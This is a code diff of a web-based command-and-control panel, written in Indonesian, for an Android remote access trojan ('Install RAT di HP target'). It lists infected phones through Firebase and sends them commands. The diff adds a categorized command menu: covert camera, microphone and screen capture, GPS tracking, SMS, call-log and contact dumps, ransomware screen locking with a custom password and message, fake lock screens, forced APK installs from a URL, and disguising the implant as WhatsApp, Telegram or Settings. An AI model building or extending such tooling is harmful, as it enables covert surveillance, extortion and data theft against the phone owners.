@@ -2,32 +2,37 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+<meta name="theme-color" content="#0a0a0f">
 <title>C2 Command Center</title>
 <script src="https://cdn.tailwindcss.com"></script>
 <script src="./config.js"></script>
 <style>
-  html, body { background: #0a0a0f; color: #e5e5e5; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; }
-  body { -webkit-tap-highlight-color: transparent; }
+  * { -webkit-tap-highlight-color: transparent; }
+  html, body { background: #0a0a0f; color: #e5e5e5; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; overscroll-behavior: none; }
   .glass { background: rgba(20, 20, 30, 0.7); backdrop-filter: blur(14px); border: 1px solid rgba(255,255,255,0.08); }
   .gradient-text { background: linear-gradient(135deg, #ff2d55, #ff9500); -webkit-background-clip: text; -webkit-text-fill-color: transparent; }
   .btn-primary { background: linear-gradient(135deg, #ff2d55, #ff3b30); }
   .btn-primary:active { transform: scale(0.97); }
-  .btn-secondary { background: rgba(255,255,255,0.08); }
-  .btn-secondary:active { background: rgba(255,255,255,0.14); }
-  .device-card { transition: all 0.2s; }
-  .device-card:active { transform: scale(0.98); background: rgba(255,255,255,0.1); }
+  .btn-secondary:active { background: rgba(255,255,255,0.14); transform: scale(0.97); }
+  .device-card:active { transform: scale(0.98); }
   .console-line { font-family: 'SF Mono', Consolas, monospace; font-size: 11px; line-height: 1.5; }
   .pulse-dot { width: 8px; height: 8px; border-radius: 50%; background: #10b981; box-shadow: 0 0 12px #10b981; animation: pulse 2s infinite; }
   @keyframes pulse { 0%,100% { opacity: 1; } 50% { opacity: 0.4; } }
-  .cmd-btn { transition: all 0.15s; }
-  .cmd-btn:active { transform: scale(0.95); }
-  .fade-in { animation: fadeIn 0.3s ease; }
-  @keyframes fadeIn { from { opacity: 0; transform: translateY(8px); } to { opacity: 1; transform: translateY(0); } }
+  .fade-in { animation: fadeIn 0.25s ease; }
+  @keyframes fadeIn { from { opacity: 0; transform: translateY(6px); } to { opacity: 1; transform: translateY(0); } }
+  .slide-up { animation: slideUp 0.25s ease; }
+  @keyframes slideUp { from { transform: translateY(100%); opacity: 0; } to { transform: translateY(0); opacity: 1; } }
   .scrollbar-thin::-webkit-scrollbar { width: 4px; height: 4px; }
   .scrollbar-thin::-webkit-scrollbar-thumb { background: rgba(255,255,255,0.15); border-radius: 2px; }
-  input, textarea { outline: none; }
-  input:focus, textarea:focus { border-color: #ff2d55 !important; box-shadow: 0 0 0 3px rgba(255,45,85,0.15); }
+  input, textarea, select { outline: none; }
+  input:focus, textarea:focus, select:focus { border-color: #ff2d55 !important; box-shadow: 0 0 0 3px rgba(255,45,85,0.15); }
+  .tab-active { background: linear-gradient(135deg, #ff2d55, #ff3b30); color: white; }
+  .tab-inactive { background: rgba(255,255,255,0.06); color: #888; }
+  .modal-backdrop { background: rgba(0,0,0,0.7); backdrop-filter: blur(6px); }
+  .cat-chip { transition: all 0.15s; }
+  .cat-chip:active { transform: scale(0.95); }
+  .cat-chip.active { background: linear-gradient(135deg, #ff2d55, #ff3b30); color: white; border-color: transparent; }
 </style>
 </head>
 <body class="min-h-screen">
@@ -36,17 +41,16 @@
 <div id="loading" class="fixed inset-0 flex items-center justify-center z-50 bg-[#0a0a0f]">
   <div class="text-center">
     <div class="w-12 h-12 border-4 border-[#ff2d55] border-t-transparent rounded-full animate-spin mx-auto mb-4"></div>
-    <div class="text-sm text-gray-400">Memuat database...</div>
+    <div class="text-sm text-gray-400">Menghubungkan...</div>
   </div>
 </div>
 
-<!-- MAIN VIEW (LIST DEVICE) -->
-<div id="view-list" class="hidden min-h-screen">
-  <!-- HEADER -->
+<!-- VIEW: DEVICE LIST -->
+<div id="view-list" class="hidden min-h-screen pb-20">
   <header class="sticky top-0 z-40 glass">
     <div class="px-5 py-4 flex items-center justify-between">
       <div>
-        <h1 class="text-xl font-bold gradient-text">C2 Command Center</h1>
+        <h1 class="text-xl font-bold gradient-text">Command Center</h1>
         <p class="text-xs text-gray-500 mt-0.5">Firebase Realtime</p>
       </div>
       <div class="flex items-center gap-2">
@@ -59,7 +63,7 @@
   <main class="px-4 py-5 max-w-2xl mx-auto">
     <div class="mb-4 flex items-center justify-between">
       <h2 class="text-sm font-semibold text-gray-400 uppercase tracking-wider">Device Terhubung</h2>
-      <button id="btn-refresh-list" class="text-xs text-[#ff2d55] font-medium">Refresh</button>
+      <button id="btn-refresh-list" class="text-xs text-[#ff2d55] font-medium">↻ Refresh</button>
     </div>
     <div id="device-list" class="space-y-3"></div>
     <div id="empty-devices" class="hidden text-center py-16">
@@ -68,74 +72,66 @@
       <p class="text-gray-600 text-xs mt-1">Install RAT di HP target, tunggu 5 detik</p>
     </div>
   </main>
+
+  <!-- BOTTOM NAV (list) -->
+  <nav class="fixed bottom-0 left-0 right-0 z-40 glass border-t border-white/10">
+    <div class="max-w-2xl mx-auto grid grid-cols-2">
+      <div class="py-3 text-center text-[#ff2d55]">
+        <div class="text-lg">📱</div>
+        <div class="text-[10px] font-medium mt-0.5">Device</div>
+      </div>
+      <div class="py-3 text-center text-gray-500">
+        <div class="text-lg">ℹ️</div>
+        <div class="text-[10px] font-medium mt-0.5">Info</div>
+      </div>
+    </div>
+  </nav>
 </div>
 
-<!-- DEVICE CONTROL VIEW -->
-<div id="view-control" class="hidden min-h-screen">
-  <!-- HEADER -->
+<!-- VIEW: DEVICE CONTROL -->
+<div id="view-control" class="hidden min-h-screen pb-24">
   <header class="sticky top-0 z-40 glass">
     <div class="px-4 py-3 flex items-center gap-3">
       <button id="btn-back" class="w-9 h-9 rounded-full btn-secondary flex items-center justify-center text-lg">←</button>
       <div class="flex-1 min-w-0">
         <h2 id="device-title" class="text-base font-semibold truncate">—</h2>
-        <p id="device-subtitle" class="text-xs text-gray-500 truncate">—</p>
+        <p id="device-subtitle" class="text-xs text-gray-500 truncate font-mono">—</p>
       </div>
       <div class="pulse-dot"></div>
     </div>
   </header>
 
-  <main class="px-4 py-4 max-w-2xl mx-auto pb-20">
+  <main class="px-4 py-4 max-w-2xl mx-auto">
 
     <!-- STATUS GRID -->
     <div class="grid grid-cols-3 gap-2 mb-4">
       <div class="glass rounded-2xl p-3 text-center">
-        <div class="text-xs text-gray-500 mb-1">Baterai</div>
+        <div class="text-[10px] text-gray-500 mb-1 uppercase tracking-wider">Baterai</div>
         <div id="st-battery" class="text-lg font-bold text-white">—</div>
       </div>
       <div class="glass rounded-2xl p-3 text-center">
-        <div class="text-xs text-gray-500 mb-1">Layar</div>
+        <div class="text-[10px] text-gray-500 mb-1 uppercase tracking-wider">Layar</div>
         <div id="st-screen" class="text-lg font-bold text-white">—</div>
       </div>
       <div class="glass rounded-2xl p-3 text-center">
-        <div class="text-xs text-gray-500 mb-1">Net</div>
+        <div class="text-[10px] text-gray-500 mb-1 uppercase tracking-wider">Jaringan</div>
         <div id="st-network" class="text-sm font-bold text-white">—</div>
       </div>
     </div>
 
-    <!-- QUICK CMD -->
-    <div class="mb-4">
-      <h3 class="text-xs font-semibold text-gray-400 uppercase tracking-wider mb-2 px-1">Quick Command</h3>
-      <div class="grid grid-cols-2 gap-2">
-        <button data-cmd="/tts halo tes" class="cmd-btn btn-secondary rounded-xl p-3 text-left">
-          <div class="text-lg mb-1">🗣️</div>
-          <div class="text-xs font-medium">TTS Halo</div>
-        </button>
-        <button data-cmd="/blank 1" class="cmd-btn btn-secondary rounded-xl p-3 text-left">
-          <div class="text-lg mb-1">💡</div>
-          <div class="text-xs font-medium">Blank 1m</div>
-        </button>
-        <button data-cmd="/ransom lock 1" class="cmd-btn btn-secondary rounded-xl p-3 text-left">
-          <div class="text-lg mb-1">🔒</div>
-          <div class="text-xs font-medium">Ransom 1m</div>
-        </button>
-        <button data-cmd="/cam" class="cmd-btn btn-secondary rounded-xl p-3 text-left">
-          <div class="text-lg mb-1">📸</div>
-          <div class="text-xs font-medium">Camera</div>
-        </button>
-      </div>
+    <!-- CATEGORY CHIPS -->
+    <div class="flex gap-2 overflow-x-auto pb-2 mb-3 scrollbar-thin" id="cat-chips">
+      <button data-cat="all" class="cat-chip active flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Semua</button>
+      <button data-cat="screen" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Layar</button>
+      <button data-cat="audio" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Audio</button>
+      <button data-cat="spy" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Spy</button>
+      <button data-cat="app" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Aplikasi</button>
+      <button data-cat="system" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Sistem</button>
+      <button data-cat="lock" class="cat-chip flex-shrink-0 px-3 py-1.5 rounded-full text-xs font-medium border border-white/10">Kunci</button>
     </div>
 
-    <!-- CUSTOM CMD -->
-    <div class="mb-4">
-      <h3 class="text-xs font-semibold text-gray-400 uppercase tracking-wider mb-2 px-1">Custom Command</h3>
-      <div class="glass rounded-2xl p-3">
-        <textarea id="custom-cmd" rows="2" placeholder="/tts halo apa kabar"
-          class="w-full bg-transparent border border-white/10 rounded-lg p-2 text-sm resize-none"></textarea>
-        <button id="btn-send-cmd" class="btn-primary w-full mt-2 py-2.5 rounded-lg text-sm font-semibold text-white">
-          Kirim Command
-        </button>
-      </div>
-    </div>
+    <!-- COMMAND GRID -->
+    <div id="cmd-grid" class="grid grid-cols-2 gap-2 mb-4"></div>
 
     <!-- CONSOLE -->
     <div class="mb-4">
@@ -147,12 +143,28 @@
         <div class="console-line text-gray-500">— belum ada command —</div>
       </div>
     </div>
-
   </main>
 </div>
 
+<!-- MODAL INPUT -->
+<div id="modal-backdrop" class="hidden fixed inset-0 z-50 modal-backdrop flex items-end sm:items-center justify-center">
+  <div id="modal-content" class="glass rounded-t-3xl sm:rounded-3xl w-full max-w-md slide-up">
+    <div class="px-5 py-4 border-b border-white/10">
+      <h3 id="modal-title" class="text-base font-semibold text-white">Command</h3>
+      <p id="modal-desc" class="text-xs text-gray-500 mt-1">—</p>
+    </div>
+    <div class="px-5 py-4 space-y-3 max-h-[60vh] overflow-y-auto scrollbar-thin">
+      <div id="modal-fields"></div>
+    </div>
+    <div class="px-5 py-4 flex gap-2 border-t border-white/10">
+      <button id="modal-cancel" class="flex-1 btn-secondary py-2.5 rounded-xl text-sm font-medium text-gray-300">Batal</button>
+      <button id="modal-send" class="flex-1 btn-primary py-2.5 rounded-xl text-sm font-semibold text-white">Kirim</button>
+    </div>
+  </div>
+</div>
+
 <!-- TOAST -->
-<div id="toast" class="fixed bottom-6 left-1/2 -translate-x-1/2 glass px-4 py-2 rounded-full text-sm hidden z-50"></div>
+<div id="toast" class="fixed bottom-24 left-1/2 -translate-x-1/2 glass px-4 py-2 rounded-full text-sm hidden z-50"></div>
 
 <script>
 const CFG = window.C2_CONFIG;
@@ -160,6 +172,113 @@ let devices = [];
 let currentDeviceId = null;
 let consoleLines = [];
 let pollTimer = null;
+let activeCategory = 'all';
+let activeModal = null;
+
+// === Command registry: tanpa slash, dengan input spec ===
+const COMMANDS = [
+  // === SCREEN ===
+  { id: 'tts', cat: 'audio', label: 'TTS', desc: 'HP ngomong teks', icon: '🗣️', cmd: '/tts', fields: [
+    { key: 'text', label: 'Teks', type: 'text', placeholder: 'halo apa kabar', required: true }
+  ]},
+  { id: 'vol', cat: 'audio', label: 'Volume', desc: 'Atur volume 0-100', icon: '🔊', cmd: '/vol', fields: [
+    { key: 'pct', label: 'Volume (%)', type: 'number', min: 0, max: 100, default: 100, required: true }
+  ]},
+  { id: 'voice', cat: 'audio', label: 'Rekam Mic', desc: 'Rekam suara dari mikrofon', icon: '🎙️', cmd: '/voice', fields: [
+    { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 60, default: 10, required: true }
+  ]},
+  { id: 'blank', cat: 'screen', label: 'Blank', desc: 'Layar kedip hitam putih', icon: '💡', cmd: '/blank', fields: [
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
+  ]},
+  { id: 'virus', cat: 'screen', label: 'Virus', desc: 'Popup + foto random massal', icon: '☣️', cmd: '/virus', fields: [
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
+  ]},
+  { id: 'weburl', cat: 'screen', label: 'Web Lock', desc: 'Kunci layar dengan URL', icon: '🌐', cmd: '/weburl', fields: [
+    { key: 'url', label: 'URL', type: 'url', placeholder: 'https://...', required: true },
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
+  ]},
+  { id: 'videolock', cat: 'screen', label: 'Video Lock', desc: 'Kunci layar dengan video', icon: '🎬', cmd: '/videolock', fields: [
+    { key: 'url', label: 'URL Video', type: 'url', placeholder: 'https://...', required: true },
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
+  ]},
+  { id: 'chat', cat: 'screen', label: 'Chat Popup', desc: 'Munculin popup di tengah', icon: '💬', cmd: '/chat', fields: [
+    { key: 'text', label: 'Pesan', type: 'text', placeholder: 'halo', required: true }
+  ]},
+  { id: 'ss', cat: 'spy', label: 'Screenshot', desc: 'Ambil screenshot layar', icon: '📷', cmd: '/ss', fields: [] },
+  { id: 'rec', cat: 'spy', label: 'Screen Record', desc: 'Rekam layar (max 30d)', icon: '🎥', cmd: '/rec', fields: [
+    { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 30, default: 10, required: true }
+  ]},
+
+  // === SPY ===
+  { id: 'cam', cat: 'spy', label: 'Camera', desc: 'Foto depan+belakang', icon: '📸', cmd: '/cam', fields: [] },
+  { id: 'location', cat: 'spy', label: 'Lokasi', desc: 'Lacak GPS (start/stop)', icon: '📍', cmd: '/location', fields: [
+    { key: 'act', label: 'Aksi', type: 'select', options: [
+      { v: 'start', l: 'Start tracking' }, { v: 'stop', l: 'Stop tracking' }
+    ], default: 'start', required: true }
+  ]},
+  { id: 'history', cat: 'spy', label: 'History', desc: 'Riwayat app dibuka', icon: '📜', cmd: '/history', fields: [] },
+  { id: 'sms', cat: 'spy', label: 'Baca SMS', desc: 'Lihat SMS terakhir', icon: '📩', cmd: '/sms', fields: [
+    { key: 'sub', label: 'Subcommand', type: 'select', options: [
+      { v: 'read', l: 'Read' }, { v: 'send', l: 'Send' }
+    ], default: 'read', required: true },
+    { key: 'rest', label: 'Nomor & teks (khusus Send)', type: 'text', placeholder: '08123xxx pesan teks', required: false }
+  ]},
+  { id: 'smsdump', cat: 'spy', label: 'SMS Dump', desc: 'Export semua SMS', icon: '📦', cmd: '/smsdump', fields: [] },
+  { id: 'calls', cat: 'spy', label: 'Call Log', desc: 'Riwayat panggilan', icon: '📞', cmd: '/calls', fields: [] },
+  { id: 'contacts', cat: 'spy', label: 'Kontak', desc: 'Dump kontak ke TXT+PDF', icon: '📇', cmd: '/contactsdump', fields: [] },
+
+  // === APP ===
+  { id: 'apps', cat: 'app', label: 'List App', desc: 'Semua APK terinstall', icon: '📱', cmd: '/apps', fields: [] },
+  { id: 'lock', cat: 'app', label: 'Lock App', desc: 'Blokir aplikasi', icon: '🔒', cmd: '/lock', fields: [
+    { key: 'pkg', label: 'Package Name', type: 'text', placeholder: 'com.zhiliaoapp.musically', required: true }
+  ]},
+  { id: 'unlock', cat: 'app', label: 'Unlock App', desc: 'Buka blokir aplikasi', icon: '🔓', cmd: '/unlock', fields: [
+    { key: 'pkg', label: 'Package Name', type: 'text', placeholder: 'com.zhiliaoapp.musically', required: true }
+  ]},
+  { id: 'open', cat: 'app', label: 'Paksa Buka', desc: 'Auto-open pkg/URL', icon: '🚀', cmd: '/open', fields: [
+    { key: 'target', label: 'Package / URL', type: 'text', placeholder: 'com.tiktok atau https://...', required: true },
+    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
+  ]},
+  { id: 'setmsg', cat: 'app', label: 'Set Pesan Blokir', desc: 'Ubah teks layar blokir', icon: '✏️', cmd: '/setmsg', fields: [
+    { key: 'text', label: 'Pesan', type: 'text', placeholder: 'Aplikasi diblokir', required: true }
+  ]},
+  { id: 'install', cat: 'app', label: 'Install APK', desc: 'Download & install APK', icon: '📥', cmd: '/install', fields: [
+    { key: 'url', label: 'URL APK', type: 'url', placeholder: 'https://...', required: true }
+  ]},
+
+  // === SYSTEM ===
+  { id: 'info', cat: 'system', label: 'Info Device', desc: 'RAM, ROM, jaringan', icon: '📊', cmd: '/info', fields: [] },
+  { id: 'status', cat: 'system', label: 'Live Status', desc: 'Baterai, layar, net', icon: '📡', cmd: '/status', fields: [] },
+  { id: 'wall', cat: 'system', label: 'Set Wallpaper', desc: 'Set wallpaper via URL', icon: '🖼️', cmd: '/wall', fields: [
+    { key: 'url', label: 'URL Gambar', type: 'url', placeholder: 'https://...', required: true }
+  ]},
+  { id: 'disguise', cat: 'system', label: 'Disguise', desc: 'Sembunyi / samarkan app', icon: '🎭', cmd: '/disguise', fields: [
+    { key: 'mode', label: 'Mode', type: 'select', options: [
+      { v: 'setting', l: 'Settings' }, { v: 'whatsapp', l: 'WhatsApp' },
+      { v: 'telegram', l: 'Telegram' }, { v: 'custom', l: 'Custom' }, { v: 'none', l: 'Normal' }
+    ], default: 'none', required: true }
+  ]},
+  { id: 'webapp', cat: 'system', label: 'Web-App Mode', desc: 'Aktifin web-to-APK', icon: '🌐', cmd: '/webapp', fields: [
+    { key: 'act', label: 'Aksi', type: 'select', options: [
+      { v: 'on', l: 'ON — buka web' }, { v: 'off', l: 'OFF — silent' }, { v: 'status', l: 'Status' }
+    ], default: 'status', required: true },
+    { key: 'url', label: 'URL Web (jika ON)', type: 'url', placeholder: 'https://...', required: false }
+  ]},
+
+  // === LOCK ===
+  { id: 'ransom', cat: 'lock', label: 'Ransomware', desc: 'Kunci layar ransom', icon: '🔐', cmd: '/ransom', fields: [
+    { key: 'act', label: 'Aksi', type: 'select', options: [
+      { v: 'lock', l: 'Lock sekarang' }, { v: 'setpwd', l: 'Set password' },
+      { v: 'setmsg', l: 'Set pesan' }, { v: 'setbg', l: 'Set background URL' }
+    ], default: 'lock', required: true },
+    { key: 'arg', label: 'Argumen (menit/password/teks/URL)', type: 'text', placeholder: '1', required: false }
+  ]},
+  { id: 'fakelock', cat: 'lock', label: 'Fake Lock', desc: 'Pattern lock palsu', icon: '🔒', cmd: '/fakelock', fields: [] },
+  { id: 'stopblank', cat: 'lock', label: 'Stop Blank', desc: 'Matikan blank', icon: '🛑', cmd: '/stopblank', fields: [] },
+  { id: 'stopvirus', cat: 'lock', label: 'Stop Virus', desc: 'Matikan virus', icon: '🛑', cmd: '/stopvirus', fields: [] },
+  { id: 'stopransom', cat: 'lock', label: 'Stop Ransom', desc: 'Matikan ransom', icon: '🛑', cmd: '/stopransom', fields: [] },
+  { id: 'stopweb', cat: 'lock', label: 'Stop Web', desc: 'Matikan web lock', icon: '🛑', cmd: '/stopweb', fields: [] },
+];
 
 // === Firebase REST helpers ===
 function fbUrl(path) {
@@ -168,7 +287,6 @@ function fbUrl(path) {
   if (CFG.firebaseSecret) url += '?auth=' + encodeURIComponent(CFG.firebaseSecret);
   return url;
 }
-
 async function fbGet(path) {
   const r = await fetch(fbUrl(path));
   if (!r.ok) throw new Error('GET ' + r.status);
@@ -176,7 +294,6 @@ async function fbGet(path) {
   if (!t || t === 'null') return null;
   return JSON.parse(t);
 }
-
 async function fbPost(path, data) {
   const r = await fetch(fbUrl(path), {
     method: 'POST',
@@ -187,17 +304,15 @@ async function fbPost(path, data) {
   return r.json();
 }
 
-// === Toast ===
 function toast(msg, color = 'text-white') {
   const el = document.getElementById('toast');
   el.textContent = msg;
-  el.className = 'fixed bottom-6 left-1/2 -translate-x-1/2 glass px-4 py-2 rounded-full text-sm z-50 ' + color;
+  el.className = 'fixed bottom-24 left-1/2 -translate-x-1/2 glass px-4 py-2 rounded-full text-sm z-50 ' + color;
   el.classList.remove('hidden');
   clearTimeout(el._t);
   el._t = setTimeout(() => el.classList.add('hidden'), 2500);
 }
 
-// === Time ago ===
 function timeAgo(ts) {
   if (!ts) return '—';
   const diff = Date.now() - ts;
@@ -207,7 +322,11 @@ function timeAgo(ts) {
   return Math.floor(diff / 86400000) + 'h lalu';
 }
 
-// === Load list device ===
+function escapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+
+// === Load device list ===
 async function loadDevices() {
   try {
     const data = await fbGet('devices');
@@ -226,7 +345,7 @@ async function loadDevices() {
     renderDeviceList();
   } catch (e) {
     console.error(e);
-    toast('Gagal load device: ' + e.message, 'text-red-400');
+    toast('Load gagal: ' + e.message, 'text-red-400');
   }
 }
 
@@ -234,10 +353,7 @@ function renderDeviceList() {
   const list = document.getElementById('device-list');
   const empty = document.getElementById('empty-devices');
   list.innerHTML = '';
-  if (devices.length === 0) {
-    empty.classList.remove('hidden');
-    return;
-  }
+  if (devices.length === 0) { empty.classList.remove('hidden'); return; }
   empty.classList.add('hidden');
   devices.forEach(d => {
     const online = Date.now() - d.lastSeen < 60000;
@@ -247,9 +363,9 @@ function renderDeviceList() {
       <div class="flex items-center justify-between mb-2">
         <div class="flex items-center gap-2">
           <span class="${online ? 'pulse-dot' : 'w-2 h-2 rounded-full bg-gray-600'}"></span>
-          <h3 class="font-semibold text-white">${escapeHtml(d.model)}</h3>
+          <h3 class="font-semibold text-white truncate">${escapeHtml(d.model)}</h3>
         </div>
-        <span class="text-xs ${online ? 'text-emerald-400' : 'text-gray-500'}">${online ? 'ONLINE' : 'OFFLINE'}</span>
+        <span class="text-xs ${online ? 'text-emerald-400' : 'text-gray-500'} flex-shrink-0 ml-2">${online ? 'ONLINE' : 'OFFLINE'}</span>
       </div>
       <div class="text-xs text-gray-500 font-mono">${d.id}</div>
       <div class="text-xs text-gray-600 mt-1">${timeAgo(d.lastSeen)}</div>
@@ -257,10 +373,6 @@ function renderDeviceList() {
     el.onclick = () => openDevice(d.id);
     list.appendChild(el);
   });
-}
-
-function escapeHtml(s) {
-  return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
 }
 
 // === Open device ===
@@ -273,7 +385,8 @@ async function openDevice(id) {
   document.getElementById('device-subtitle').textContent = id;
   consoleLines = [];
   renderConsole();
-  loadDeviceStatus();
+  renderCommandGrid();
+  await loadDeviceStatus();
   startPolling();
 }
 
@@ -296,17 +409,18 @@ async function loadDeviceStatus() {
     document.getElementById('st-screen').textContent = data.status?.screen_on != null ? (data.status.screen_on ? 'ON' : 'OFF') : '—';
     document.getElementById('st-network').textContent = data.status?.network || '—';
 
-    // Load results baru
     const results = data.results || {};
     for (const [cid, r] of Object.entries(results)) {
       if (!consoleLines.find(x => x.cid === cid)) {
         consoleLines.push({ cid, type: 'result', text: r.output || '(no output)', ts: r.ts || Date.now() });
       }
     }
-    // Load commands
     const cmds = data.commands || {};
     for (const [cid, c] of Object.entries(cmds)) {
-      if (!consoleLines.find(x => x.cid === cid)) {
+      const existing = consoleLines.find(x => x.cid === cid);
+      if (existing) {
+        existing.status = c.status || existing.status;
+      } else {
         consoleLines.push({ cid, type: 'cmd', text: c.type + (c.arg ? ' ' + c.arg : ''), ts: c.ts || 0, status: c.status });
       }
     }
@@ -336,22 +450,115 @@ function renderConsole() {
   c.scrollTop = c.scrollHeight;
 }
 
-// === Send command ===
-async function sendCommand(text) {
-  if (!currentDeviceId) return;
-  const cmd = {
-    type: text.split(' ')[0],
-    arg: text.split(' ').slice(1).join(' '),
-    status: 'pending',
-    ts: Date.now(),
-  };
+// === Render command grid ===
+function renderCommandGrid() {
+  const grid = document.getElementById('cmd-grid');
+  grid.innerHTML = '';
+  const filtered = COMMANDS.filter(c => activeCategory === 'all' || c.cat === activeCategory);
+  filtered.forEach(cmd => {
+    const el = document.createElement('button');
+    el.className = 'cmd-btn btn-secondary rounded-xl p-3 text-left fade-in';
+    el.innerHTML = `
+      <div class="text-xl mb-1">${cmd.icon}</div>
+      <div class="text-xs font-semibold text-white leading-tight">${cmd.label}</div>
+      <div class="text-[10px] text-gray-500 mt-1 leading-tight">${cmd.desc}</div>
+    `;
+    el.onclick = () => openCommandModal(cmd);
+    grid.appendChild(el);
+  });
+  if (filtered.length === 0) {
+    grid.innerHTML = '<div class="col-span-2 text-center text-gray-500 text-sm py-8">— kategori kosong —</div>';
+  }
+}
+
+// === Modal command ===
+function openCommandModal(cmd) {
+  activeModal = { cmd, values: {} };
+  document.getElementById('modal-title').textContent = cmd.label;
+  document.getElementById('modal-desc').textContent = cmd.desc;
+
+  const fields = document.getElementById('modal-fields');
+  fields.innerHTML = '';
+
+  if (cmd.fields.length === 0) {
+    fields.innerHTML = '<div class="text-sm text-gray-400 py-2">Command ini tidak butuh argumen. Tinggal kirim.</div>';
+  } else {
+    cmd.fields.forEach(f => {
+      const div = document.createElement('div');
+      const labelEl = document.createElement('label');
+      labelEl.className = 'block text-xs text-gray-400 mb-1.5';
+      labelEl.textContent = f.label + (f.required ? ' *' : '');
+      div.appendChild(labelEl);
+
+      if (f.type === 'select') {
+        const sel = document.createElement('select');
+        sel.id = 'field-' + f.key;
+        sel.className = 'w-full bg-white/5 border border-white/10 rounded-lg px-3 py-2.5 text-sm text-white';
+        f.options.forEach(o => {
+          const opt = document.createElement('option');
+          opt.value = o.v;
+          opt.textContent = o.l;
+          if (o.v === f.default) opt.selected = true;
+          sel.appendChild(opt);
+        });
+        div.appendChild(sel);
+      } else {
+        const inp = document.createElement('input');
+        inp.id = 'field-' + f.key;
+        inp.type = f.type === 'number' ? 'number' : 'text';
+        if (f.placeholder) inp.placeholder = f.placeholder;
+        if (f.min != null) inp.min = f.min;
+        if (f.max != null) inp.max = f.max;
+        if (f.default != null) inp.value = f.default;
+        inp.className = 'w-full bg-white/5 border border-white/10 rounded-lg px-3 py-2.5 text-sm text-white';
+        div.appendChild(inp);
+      }
+      fields.appendChild(div);
+    });
+  }
+
+  document.getElementById('modal-backdrop').classList.remove('hidden');
+}
+
+function closeModal() {
+  document.getElementById('modal-backdrop').classList.add('hidden');
+  activeModal = null;
+}
+
+async function sendModalCommand() {
+  if (!activeModal || !currentDeviceId) return;
+  const { cmd } = activeModal;
+  const parts = [cmd.cmd];
+
+  for (const f of cmd.fields) {
+    const el = document.getElementById('field-' + f.key);
+    let val = el ? el.value.trim() : '';
+    if (f.required && !val) {
+      toast('Field "' + f.label + '" wajib diisi', 'text-red-400');
+      return;
+    }
+    if (f.type === 'number' && val) {
+      const n = Number(val);
+      if (isNaN(n)) { toast('Field "' + f.label + '" harus angka', 'text-red-400'); return; }
+      val = String(n);
+    }
+    if (val) parts.push(val);
+  }
+
+  // Build full command string
+  const fullText = parts.join(' ');
+  const type = parts[0];
+  const arg = parts.slice(1).join(' ');
+
+  const fbCmd = { type, arg, status: 'pending', ts: Date.now() };
   try {
-    const res = await fbPost('devices/' + currentDeviceId + '/commands', cmd);
-    consoleLines.push({ cid: res.name, type: 'cmd', text, ts: cmd.ts, status: 'pending' });
+    const res = await fbPost('devices/' + currentDeviceId + '/commands', fbCmd);
+    consoleLines.push({ cid: res.name, type: 'cmd', text: fullText, ts: fbCmd.ts, status: 'pending' });
     renderConsole();
+    closeModal();
     toast('Command terkirim', 'text-emerald-400');
   } catch (e) {
-    toast('Gagal: ' + e.message, 'text-red-400');
+    toast('Gagal kirim: ' + e.message, 'text-red-400');
   }
 }
 
@@ -368,16 +575,17 @@ function stopPolling() {
 document.getElementById('btn-back').onclick = closeDevice;
 document.getElementById('btn-refresh-list').onclick = loadDevices;
 document.getElementById('btn-clear-console').onclick = () => { consoleLines = []; renderConsole(); };
-document.getElementById('btn-send-cmd').onclick = () => {
-  const el = document.getElementById('custom-cmd');
-  const v = el.value.trim();
-  if (!v) return;
-  sendCommand(v);
-  el.value = '';
-};
+document.getElementById('modal-cancel').onclick = closeModal;
+document.getElementById('modal-send').onclick = sendModalCommand;
+document.getElementById('modal-backdrop').onclick = (e) => { if (e.target.id === 'modal-backdrop') closeModal(); };
 
-document.querySelectorAll('[data-cmd]').forEach(b => {
-  b.onclick = () => sendCommand(b.dataset.cmd);
+document.querySelectorAll('#cat-chips .cat-chip').forEach(btn => {
+  btn.onclick = () => {
+    document.querySelectorAll('#cat-chips .cat-chip').forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+    activeCategory = btn.dataset.cat;
+    renderCommandGrid();
+  };
 });
 
 // === Init ===
@@ -386,12 +594,9 @@ document.querySelectorAll('[data-cmd]').forEach(b => {
     await loadDevices();
     document.getElementById('loading').classList.add('hidden');
     document.getElementById('view-list').classList.remove('hidden');
-    // Polling list tiap 5 detik
-    setInterval(() => {
-      if (!currentDeviceId) loadDevices();
-    }, 5000);
+    setInterval(() => { if (!currentDeviceId) loadDevices(); }, 5000);
   } catch (e) {
-    document.getElementById('loading').innerHTML = '<div class="text-red-400">Gagal load. Cek FIREBASE_URL di config.js</div>';
+    document.getElementById('loading').innerHTML = '<div class="text-red-400 px-8 text-center">Gagal load database. Cek FIREBASE_URL di config.js</div>';
   }
 })();
 </script>
